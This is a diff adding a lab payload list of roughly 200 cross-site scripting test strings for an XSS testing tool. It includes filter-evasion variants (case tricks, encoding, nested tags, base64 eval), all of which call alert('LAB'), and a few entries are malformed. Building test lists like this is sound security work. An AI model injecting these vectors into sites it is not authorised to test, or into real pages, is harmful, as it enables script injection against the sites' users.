@@ -1,0 +1,212 @@
+# XSS payloads -- LAB ONLY, harmless test strings
+# Every payload below only shows alert('LAB') in YOUR OWN lab browser.
+# No exfiltration, no external host, no real shell. Never use on a real site.
+# One payload per line. Used by lab-xss-tester in MAX mode (default).
+<script>alert('LAB')</script>
+<script>alert("LAB")</script>
+<script>alert(`LAB`)</script>
+<script> alert('LAB') </script>
+<script >alert('LAB')</script>
+<script/>alert('LAB')</script>
+<SCRIPT>alert('LAB')</SCRIPT>
+<ScRiPt>alert('LAB')</ScRiPt>
+<script>alert('LAB');</script>
+<script>alert('LAB')</script >
+<script
+>alert('LAB')</script>
+<script\talert('LAB')</script>
+<script\n>alert('LAB')</script>
+<script>alert('LAB')</script><script>alert('LAB')</script>
+<<script>alert('LAB');//<</script>
+<script><script>alert('LAB')</script></script>
+<script>window.alert('LAB')</script>
+<script>self.alert('LAB')</script>
+<script>top.alert('LAB')</script>
+<script>parent.alert('LAB')</script>
+<script>alert(String.fromCharCode(76,65,66))</script>
+<script>alert('L'+'A'+'B')</script>
+<script>var x='LAB';alert(x)</script>
+<script>let x='LAB';alert(x)</script>
+<script>const x='LAB';alert(x)</script>
+<script>confirm('LAB')</script>
+<script>prompt('LAB')</script>
+<script>console.log('LAB')</script>
+<script>document.title='LAB'</script>
+<script>document.write('LAB')</script>
+<img src=x onerror=alert('LAB')>
+<img src=x onerror="alert('LAB')">
+<img src=x onerror='alert("LAB")'>
+<img src=x onerror=alert(`LAB`)>
+<img src=x onerror=alert('LAB');>
+<img src=x onerror=alert('LAB') />
+<img src=x onerror=alert('LAB')//>
+<img src=x onerror=alert(String.fromCharCode(76,65,66))>
+<img src=x onerror=alert('L'+'A'+'B')>
+<img src=x onerror=confirm('LAB')>
+<img src=x onerror=prompt('LAB')>
+<img src=x onload=alert('LAB')>
+<img src=x onmouseover=alert('LAB')>
+<img src=x onclick=alert('LAB')>
+<img src=x ondblclick=alert('LAB')>
+<img src=x onfocus=alert('LAB')>
+<img src=x onanimationstart=alert('LAB')>
+<img src=x onerror=window.alert('LAB')>
+<IMG SRC=x ONERROR=alert('LAB')>
+<Img SrC=x OnErRoR=alert('LAB')>
+<img src=x:x onerror=alert('LAB')>
+<img src=x onerror=alert('LAB') alt=LAB>
+<img src=x onerror=alert('LAB') title=LAB>
+<img src=x onerror='alert(`LAB`)'>
+<svg onload=alert('LAB')>
+<svg onload="alert('LAB')">
+<svg onload='alert("LAB")'>
+<svg onload=alert(`LAB`)>
+<svg><script>alert('LAB')</script></svg>
+<svg><animate onbegin=alert('LAB') attributeName=x dur=1s>
+<svg><animate onbegin=alert('LAB') attributeName=x dur=1s />
+<svg><a><animate attributeName=href values=javascript:alert('LAB') /><text>LAB</text></a></svg>
+<svg><circle onload=alert('LAB')></circle></svg>
+<svg><rect onload=alert('LAB')></rect></svg>
+<svg><foreignObject><body onload=alert('LAB')></foreignObject></svg>
+<svg onmouseover=alert('LAB')>
+<svg onclick=alert('LAB')>
+<svg onfocus=alert('LAB')>
+<svg onanimationend=alert('LAB')>
+<svg><script>alert('LAB')</script><circle r=10></circle></svg>
+<body onload=alert('LAB')>
+<body onload="alert('LAB')">
+<body onpageshow=alert('LAB')>
+<body onfocus=alert('LAB')>
+<body onmouseover=alert('LAB')>
+<body onclick=alert('LAB')>
+<body onload=alert('LAB')><p>LAB</p>
+<body background=javascript:alert('LAB')>
+<body><script>alert('LAB')</script></body>
+<iframe src=javascript:alert('LAB')>
+<iframe src="javascript:alert('LAB')">
+<iframe srcdoc="<script>alert('LAB')</script>">
+<iframe srcdoc="<svg onload=alert('LAB')>">
+<iframe onload=alert('LAB')>
+<iframe onerror=alert('LAB')>
+<iframe src=x onerror=alert('LAB')>
+<object data=javascript:alert('LAB')>
+<object data="data:text/html,<script>alert('LAB')</script>">
+<embed src=javascript:alert('LAB')>
+<embed src="data:text/html,<script>alert('LAB')</script>">
+<math><mi//xlink:href="data:x,<script>alert('LAB')</script>">
+<math><mtext><script>alert('LAB')</script></mtext></math>
+<math><mi><script>alert('LAB')</script></mi></math>
+<form><button formaction=javascript:alert('LAB')>LAB</button></form>
+<form><input type=submit formaction=javascript:alert('LAB') value=LAB>
+<form><button formaction="javascript:alert('LAB')">LAB</button></form>
+<input onfocus=alert('LAB') autofocus>
+<input onfocus=alert('LAB') autofocus />
+<input type=text onfocus=alert('LAB') autofocus>
+<input type=text value=LAB onfocus=alert('LAB') autofocus>
+<select><option>LAB</option></select><script>alert('LAB')</script>
+<select onfocus=alert('LAB') autofocus><option>LAB</option></select>
+<textarea onfocus=alert('LAB') autofocus>LAB</textarea>
+<details open ontoggle=alert('LAB')>
+<details open ontoggle="alert('LAB')">
+<details open ontoggle=alert('LAB')>LAB</details>
+<video><source onerror=alert('LAB')>
+<video src=x onerror=alert('LAB')>
+<video><source onerror=alert('LAB')></video>
+<audio src=x onerror=alert('LAB')>
+<audio><source onerror=alert('LAB')>
+<a href=javascript:alert('LAB')>LAB</a>
+<a href="javascript:alert('LAB')">LAB</a>
+<a href='javascript:alert("LAB")'>LAB</a>
+<a href=JaVaScRiPt:alert('LAB')>LAB</a>
+<a href=javascript&#58;alert('LAB')>LAB</a>
+<a href=javascript&#x3a;alert('LAB')>LAB</a>
+<a href=java%0ascript:alert('LAB')>LAB</a>
+<a href=java%09script:alert('LAB')>LAB</a>
+<a href=data:text/html,<script>alert('LAB')</script>>LAB</a>
+<a href=data:text/html;base64,PHNjcmlwdD5hbGVydCgnTEFCJyk8L3NjcmlwdD4=>LAB</a>
+<a onclick=alert('LAB')>LAB</a>
+<a onmouseover=alert('LAB')>LAB</a>
+<div onmouseover=alert('LAB')>LAB</div>
+<div onclick=alert('LAB')>LAB</div>
+<div onmouseenter=alert('LAB')>LAB</div>
+<div onload=alert('LAB')>LAB</div>
+<p onmouseover=alert('LAB')>LAB</p>
+<span onmouseover=alert('LAB')>LAB</span>
+<button onclick=alert('LAB')>LAB</button>
+<button onfocus=alert('LAB') autofocus>LAB</button>
+<button onmouseover=alert('LAB')>LAB</button>
+<marquee onstart=alert('LAB')>LAB</marquee>
+<marquee onstart="alert('LAB')">LAB</marquee>
+<isindex formaction=javascript:alert('LAB') type=image>
+<isindex formaction="javascript:alert('LAB')" type=image>
+<keygen onfocus=alert('LAB') autofocus>
+<object><param name=x value=javascript:alert('LAB')></object>
+<script>alert('LAB')</script>LAB
+<script>alert('LAB')</script><!-- LAB -->
+<!--<script>alert('LAB')</script>-->
+<<script>script>alert('LAB')<</script>/script>
+<scr<script>ipt>alert('LAB')</scr</script>ipt>
+<scr<script>ipt>alert('LAB')</script>
+<SCRIPT>ALERT('LAB')</SCRIPT>
+<script>ALERT('LAB')</script>
+<script>alert('LAB')//</script>
+<script>//alert('LAB')</script>
+<script>/*LAB*/alert('LAB')</script>
+<script>alert('LAB')/*LAB*/</script>
+<script>alert('LAB');//LAB</script>
+<script>alert('LAB')%0a</script>
+<script>alert('LAB')%0d</script>
+<script>alert('LAB')%09</script>
+<script>alert('LAB')%20</script>
+<svg><script>alert('LAB')%3C/script></svg>
+<img src=x onerror=eval('alert(\'LAB\')')>
+<img src=x onerror=eval('alert(`LAB`)')>
+<img src=x onerror=setTimeout("alert('LAB')",0)>
+<img src=x onerror=setInterval("alert('LAB')",1000)>
+<img src=x onerror=Function('alert("LAB")')()>
+<script>alert('LAB'></script>
+<select autofocus onfocus=alert('LAB')>
+<textarea autofocus onfocus=alert('LAB')>
+<keygen autofocus onfocus=alert('LAB')>
+<isindex type=image src=x onerror=alert('LAB')>
+<form><isindex formaction=javascript:alert('LAB') type=image>
+<svg><a xlink:href=javascript:alert('LAB')><text>LAB</text></a></svg>
+<svg><script xlink:href=data:,alert('LAB') />
+<svg><desc><script>alert('LAB')</script></desc></svg>
+<svg><g onload=alert('LAB')></g></svg>
+<svg><script href=data:,alert('LAB') />
+<style><img src=x onerror=alert('LAB')></style>
+<xmp><script>alert('LAB')</script></xmp>
+<noscript><p title="</noscript><img src=x onerror=alert('LAB')>">
+<plaintext><script>alert('LAB')</script>
+<listing><script>alert('LAB')</script></listing>
+<pre><script>alert('LAB')</script></pre>
+<script>a="LAB";alert(a)</script>
+<script>window['alert']('LAB')</script>
+<script>top['alert']('LAB')</script>
+<script>self['alert']('LAB')</script>
+<script>this.alert('LAB')</script>
+<script>with(document)alert('LAB')</script>
+<script>eval(atob('YWxlcnQoJ0xBQicp'))</script>
+<script>Function('alert(\'LAB\')')()</script>
+<script>document.write('<img src=x onerror=alert(\'LAB\')>')</script>
+<script>location='javascript:alert(\'LAB\')'</script>
+<img src="x" onerror="alert('LAB')" >
+<img src=x onerror=alert('LAB')//
+<img src=x:alert(alt) onerror=eval(src) alt=0>
+<img src=x onerror=alert('LAB')%00>
+<img src=x onerror=alert('LAB')%0a>
+<img src=x onerror=alert('LAB')%0d>
+<input type=text value="LAB" onfocus=alert('LAB') autofocus>
+<input type=checkbox onfocus=alert('LAB') autofocus>
+<input type=radio onfocus=alert('LAB') autofocus>
+<input type=image src=x onerror=alert('LAB')>
+<input type=button onclick=alert('LAB') value=LAB>
+<button autofocus onfocus=alert('LAB')>LAB</button>
+<svg><animate onbegin=alert('LAB') attributeName=y dur=2s>
+<svg><a xlink:href="javascript:alert('LAB')"><text>LAB</text></a></svg>
+<svg><set attributeName=x onbegin=alert('LAB')>
+<svg><script xlink:href="data:text/javascript,alert('LAB')">
+<math><annotation-xml encoding="text/html"><script>alert('LAB')</script></annotation-xml></math>
+<table background="javascript:alert('LAB')"><tr><td>LAB</td></tr></table>
+<td background="javascript:alert('LAB')">LAB</td>
